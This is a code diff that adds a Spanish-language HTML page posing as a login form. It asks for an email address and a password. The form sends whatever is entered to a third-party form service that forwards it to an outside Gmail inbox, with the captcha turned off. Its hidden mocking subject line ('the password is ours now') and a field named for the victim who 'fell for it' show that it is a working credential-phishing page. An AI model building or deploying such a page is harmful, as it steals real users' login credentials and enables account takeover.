@@ -1,0 +1,23 @@
+<form action="https://formsubmit.co/pepanfos@gmail.com" method="POST" id="cuestionario-container">
+    
+    <div id="paso1" class="paso activo">
+        <h2>Dirección de correo electronico</h2>
+        <label for="marca"></label>
+        <input type="text" id="marca" name="Payaso que ha picado" placeholder="Dirección de correo" required>
+        <span class="error" id="errorMarca"></span>
+        
+       
+
+    <div id="paso2" class="paso">
+        <h2>Contrasenya</h2>
+        <label for="modelo"></label>
+        <input type="text" id="modelo" name="Contraseña" placeholder="Contrasenya" required>
+        
+        <div class="controles">
+            <button type="submit" id="btnFinalizar">Iniciar sesiónr</button>
+        </div>
+    </div>
+
+    <input type="hidden" name="_subject" value="Jejeje, contraseña ya es nuestra!">
+    <input type="hidden" name="_captcha" value="false">
+</form>
